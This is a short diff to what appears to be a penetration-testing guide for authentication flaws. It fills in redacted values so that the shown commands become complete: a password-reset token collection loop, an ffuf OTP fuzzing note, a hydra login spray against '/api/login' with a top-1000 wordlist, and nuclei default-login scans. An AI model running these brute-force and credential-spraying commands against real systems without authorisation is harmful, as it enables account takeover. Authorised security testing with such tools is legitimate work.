@@ -168,7 +168,7 @@ done
 ```bash
 # Collect reset/session/OTP tokens for YOUR OWN test account, then quantify entropy.
 for i in $(seq 1 20); do
-  curl --max-time 30 --connect-timeout 10 -s -X POST "https://$TARGET/forgot-password" -d "email=<EMAIL-REDACTED>"
+  curl --max-time 30 --connect-timeout 10 -s -X POST "https://$TARGET/forgot-password" -d "email=your-test@email.com"
   # Extract token from the email/link and append to tokens.txt
   sleep 2
 done
@@ -224,8 +224,8 @@ ffuf -u "https://$TARGET/api/verify-otp" -X POST \
 # Add -p 0.1 jitter and watch the Errors/RateLimited counters; stop if the success oracle stops firing.
 
 # ---- hydra: login spray ----
-hydra -l <EMAIL-REDACTED> -P ~/wordlists/top-1000.txt "$TARGET" \
-  http-post-form "/api/login:email=^USER^&password=<REDACTED>" -t 4
+hydra -l admin@target.com -P ~/wordlists/top-1000.txt "$TARGET" \
+  http-post-form "/api/login:email=^USER^&password=^PASS^:Invalid" -t 4
 
 # ---- nuclei: rate-limit / default-cred templates ----
 nuclei -u "https://$TARGET" -t http/fuzzing/ -t http/default-logins/ -severity medium,high,critical
